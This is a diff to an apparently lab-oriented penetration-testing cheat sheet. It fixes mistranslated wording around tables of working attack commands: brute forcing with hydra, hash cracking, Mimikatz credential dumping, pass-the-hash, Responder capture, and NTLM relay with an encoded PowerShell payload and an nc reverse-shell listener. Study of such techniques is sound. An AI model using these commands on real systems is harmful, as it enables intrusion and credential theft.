 | 2 | **Kali** | `psql -h 10.10.10.10 -p 2345 -U postgres` | Now connect directly to port 2345 Target and it will be as if you are connecting to the database! |
@@ -9743,7 +9743,7 @@ sqlmap -u "..." --tamper=between,space2comment,randomcase --batch
 
 **Mostly used tampers:**
 
-| Thumper | Application |
+| Tamper | Application |
 |-------|--------|
 | `space2comment` | `/* */` replace space |
 | `between` | `BETWEEN` replaces `>` |
@@ -12288,7 +12288,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.3 Attack 1: SSH Brute Force (non-standard port)
 **🎯 When used:** You have an SSH on a strange port (eg 2222) and you have a username.
 
-| Step | On which car? | What order do you give?                                                                      | Why (simple)                                                    |
+| Step | Where to run it? | What order do you give?                                                                      | Why (simple)                                                    |
 | ---- | -------------- | ---------------------------------------------------------------------------------- | -------------------------------------------------------------- |
 | 1    | Kali           | `sudo nmap -sV -p 2222 10.10.10.10`                                             | "Check whether port 2222 is really SSH or not"                         |
 | 2    | Kali           | `cd /usr/share/wordlists/`                                                         | "Go to where the list of passwords is"                                 |
@@ -12300,7 +12300,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.4 Attack 2: RDP Password Spraying
 **🎯 When used:** You have a username list and a specific password. Do you want to see which users have that password?
 
-| Step | On which car? | What order do you give?                                                                                    | Why (simple)                                         |
+| Step | Where to run it? | What order do you give?                                                                                    | Why (simple)                                         |
 | ---- | -------------- | ------------------------------------------------------------------------------------------------ | --------------------------------------------------- |
 | 1    | Kali           | `echo -e "daniel\njustin" \| sudo tee -a /usr/share/wordlists/dirb/others/names.txt`             | "Write the names of the users in a file"                  |
 | 2    | Kali           | `hydra -L /usr/share/wordlists/dirb/others/names.txt -p "SuperS3cure1337#" rdp://10.10.10.10` | "Test this fixed password for all users on RDP" |
@@ -12310,7 +12310,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.5 Attack 3: HTTP POST Login Form
 **🎯 When used:** You have a web login page (like TinyFileManager) and you want to find its password.
 
-| Step | On which car? | What order do you give?                                                                                                                                  | Why (simple)                                                                             |
+| Step | Where to run it? | What order do you give?                                                                                                                                  | Why (simple)                                                                             |
 | ---- | -------------- | ---------------------------------------------------------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------- |
 | 1    | Kali           | (Make a wrong login with Burp Suite and see what error message comes)                                                                                  | "Understand what the site says when the password is wrong"                                                |
 | 2    | Kali           | `hydra -l user -P /usr/share/wordlists/rockyou.txt 10.10.10.10 http-post-form "/index.php:fm_usr=user&fm_pwd=^PASS^:Login failed. Invalid"` | "Go test the passwords in the login form. There is no `Login failed` anywhere, that means the password is correct!" |
@@ -12320,7 +12320,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.6 Attack 4: Cracking the hash with Hashcat (example SHA-256)
 **🎯 When used:** You have a text hash and you want to find its original password.
 
-| Step | On which car? | What order do you give?                                                                                                                 | Why (simple)                                   |
+| Step | Where to run it? | What order do you give?                                                                                                                 | Why (simple)                                   |
 | ---- | -------------- | ----------------------------------------------------------------------------------------------------------------------------- | --------------------------------------------- |
 | 1    | Kali           | `hash-identifier`<br>`hashid -m '<hash>'`<br>`haiti '<hash>'`                                                                 | "Find out what kind of hash this is (MD5, SHA256, NTLM...)" |
 | 2    | Kali           | `hashcat -b`                                                                                                                  | "See how fast your computer can crack"    |
@@ -12330,7 +12330,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.7 Attack 5: Mutating Wordlists (Rule-based Attack)
 **🎯 When used:** The password in the list is not simple, but it is similar (for example, `computer` → `Computer123!`)
 
-| Step | On which car? | What order do you give?                                                                     | Why (simple)                                         |
+| Step | Where to run it? | What order do you give?                                                                     | Why (simple)                                         |
 | ---- | -------------- | --------------------------------------------------------------------------------- | --------------------------------------------------- |
 | 1    | Kali           | `echo \$1 > demo.rule`                                                            | "Write a rule: add 1 to the end of every password" |
 | 2    | Kali           | `hashcat -r demo.rule --stdout demo.txt`                                          | "See how passwords change"                    |
@@ -12341,7 +12341,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.8 Attack 6: KeePass Master Password Cracking
 **🎯 When used:** You found the `.kdbx` file (KeePass database) but you don't have the password.
 
-| Step | On which car? | What order do you give?                                                                                                           | Why (simple)                         |
+| Step | Where to run it? | What order do you give?                                                                                                           | Why (simple)                         |
 | ---- | -------------- | ----------------------------------------------------------------------------------------------------------------------- | ----------------------------------- |
 | 1    | Windows is hacked  | `Get-ChildItem -Path C:\ -Include *.kdbx -File -Recurse`                                                                | "Look for the KeePass file"           |
 | 2    | Kali           | `keepass2john Database.kdbx > keepass.hash`                                                                             | "Convert KeePass file to hash"    |
@@ -12353,7 +12353,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.9 Attack 7: SSH Private Key Passphrase Cracking
 **🎯 When used:** You have a private key `id_rsa`, but when you type `ssh`, it asks you for a password (passphrase).
 
-| Step | On which car? | What order do you give?                                             | Why (simple)                               |
+| Step | Where to run it? | What order do you give?                                             | Why (simple)                               |
 | ---- | -------------- | --------------------------------------------------------- | ----------------------------------------- |
 | 1    | Kali           | `ssh -i id_rsa -p 2222 user@10.10.10.10`               | "Try to see if it wants a password key or not" |
 | 2    | Kali           | `ssh2john id_rsa > ssh.hash`                              | "Convert SSH key to crackable hash"     |
@@ -12365,7 +12365,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.10 Attack 8: NTLM Hash Dump with Mimikatz
 **🎯 When it is used:** You have access to Windows and you want to extract user password hashes.
 
-| Step | On which car? | What order do you give?                                                                                                 | Why (simple)                                          |
+| Step | Where to run it? | What order do you give?                                                                                                 | Why (simple)                                          |
 | ---- | -------------- | ------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------- |
 | 1    | Windows         | `Get-LocalUser`                                                                                               | "See what users are on the system"                    |
 | 2    | Windows         | `.\mimikatz.exe`                                                                                              | "Open Mimikatz"                                 |
@@ -12379,7 +12379,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.11 Attack 9: Pass-the-Hash (no crack!)
 **🎯 When used:** You have NTLM hash but don't want/can't crack it. You enter directly with the hash.
 
-| Step | On which car? | What order do you give? | Why (simple) |
+| Step | Where to run it? | What order do you give? | Why (simple) |
 | ---- | -------------- | ------------------------------------------------------------------------------------------------------------------------ | ---------------------------------------------------------- |
 | 1    | Kali | `smbclient \\\\10.10.10.10\\secrets -U Administrator --pw-nt-hash 7a38310ea6f0027ee955abed1762964b` | "Connect to Fileshare with NTLM hash, without knowing the password" |
 | 2    | Kali | `impacket-psexec -hashes 00000000000000000000000000000000:7a38310ea6f0027ee955abed1762964b Administrator@10.10.10.10` | "With the same hash, get a SYSTEM shell on that computer" |
@@ -12389,7 +12389,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.12 Attack 10: Net-NTLMv2 Capture with Responder
 **🎯 When it is used:** You are in the internal network and you want to get the password of another user when they connect to you.
 
-| Step | On which car? | What order do you give?                                                        | Why (simple)                                          |
+| Step | Where to run it? | What order do you give?                                                        | Why (simple)                                          |
 | ---- | -------------- | -------------------------------------------------------------------- | ---------------------------------------------------- |
 | 1    | Kali           | `ip a`                                                               | "See what IP Kali is in the internal network"                    |
 | 2    | Kali           | `sudo responder -I tap0`                                             | "Listen so that when someone wants to connect with you, get their hash" |
@@ -12402,7 +12402,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.13 Attack 11: Net-NTLMv2 Relay (no crack!)
 **🎯 When used:** You want to pass the received hash directly to another computer and execute code there.
 
-| Step | On which car?      | What order do you give?                                                                                  | Why (simple)                                                          |
+| Step | Where to run it?      | What order do you give?                                                                                  | Why (simple)                                                          |
 | ---- | ------------------- | ---------------------------------------------------------------------------------------------- | -------------------------------------------------------------------- |
 | 1    | Kali                | `impacket-ntlmrelayx --no-http-server -smb2support -t 10.10.10.10 -c "powershell -enc ..."` | "Any SMB hash you got, send it to 10.10.10.10 and run powershell there" |
 | 2    | Cali (another terminal) | `nc -nvlp 8080`                                                                                | "Listen for reverse shell"                                      |
@@ -12414,7 +12414,7 @@ type C:\Windows\System32\mimilsa.log
 ## 13.14 Attack 12: Bypassing Credential Guard with SSP Injection
 **🎯 When used:** Mimikatz cannot hash because Credential Guard is on. You must get a plaintext password.
 
-| Step | On which car? | What order do you give?                                                           | Why (simple)                                                    |
+| Step | Where to run it? | What order do you give?                                                           | Why (simple)                                                    |
 | ---- | -------------- | ----------------------------------------------------------------------- | -------------------------------------------------------------- |
 | 1    | Windows         | `Get-ComputerInfo`                                                      | "Check whether Credential Guard is on or not"                           |
 | 2    | Windows         | `.\mimikatz.exe`                                                        | "Open Mimikatz"                                           |
@@ -13217,7 +13217,7 @@ sudo apt install shellter
 sudo apt install wine
 ```
 
-### 14.10.1 no needed
+### 14.10.1 32-bit Wine setup
 ```cmd
 sudo dpkg --add-architecture i386 && apt-get update &&
 apt-get install wine32
@@ -13748,7 +13748,7 @@ Why is it important?
 
 - Causes an error, warning, or unexpected behavior
 
-- It is usually troublesome in the labia
+- It is usually troublesome in the lab
 
 
 ---
@@ -15626,7 +15626,7 @@ ssh2john id_rsa > ssh.hash && john ssh.hash
 | 79 | Finger | user enum |
 | 80/443/8080/8443 | HTTP(S) | whatweb, dir brute, vhost |
 | 88 | Kerberos | kerbrute, ASREP, Kerberoast |
-| 110/995 | POP3 | creds, reading desire |
+| 110/995 | POP3 | creds, read emails |
 | 111 | rpcbind | showmount, rpcinfo |
 | 123/udp | NTP | monlist, edition |
 | 135/139/445 | SMB/RPC | enum4linux-ng, nxc, null session |
